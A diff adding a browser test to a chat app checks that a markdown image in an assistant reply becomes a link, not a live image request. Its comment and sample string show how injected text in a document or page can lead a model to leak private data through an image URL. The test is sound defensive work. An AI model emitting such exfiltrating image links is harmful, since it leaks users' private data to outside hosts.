@@ -278,3 +278,17 @@ test('attachments: text inlined, images as image blocks; phone fit', async ({ pa
   await expect(page.getByAltText('dot.png')).toBeVisible();
   expect(await page.evaluate(() => document.documentElement.scrollWidth - innerWidth)).toBeLessThanOrEqual(0);
 });
+
+test('an image in a reply is a link, not a request to the site it is on', async ({ page }) => {
+  const asked: string[] = [];
+  await page.route(/\.example\//, (r) => { asked.push(r.request().url()); return r.abort(); });
+  await mockAnthropic(page);
+  await open(page);
+  // A document or web page can make a model write this, with private text in the address.
+  await say(page, 'x** ![Chart](https://img.example/a.png?q=secret) **y');
+  const reply = page.getByTestId('msg-assistant');
+  await expect(reply.getByRole('link', { name: 'Chart' })).toHaveAttribute('href', 'https://img.example/a.png?q=secret');
+  await expect(reply.locator('img[src]')).toHaveCount(0);
+  await page.waitForTimeout(300);
+  expect(asked).toEqual([]);
+});
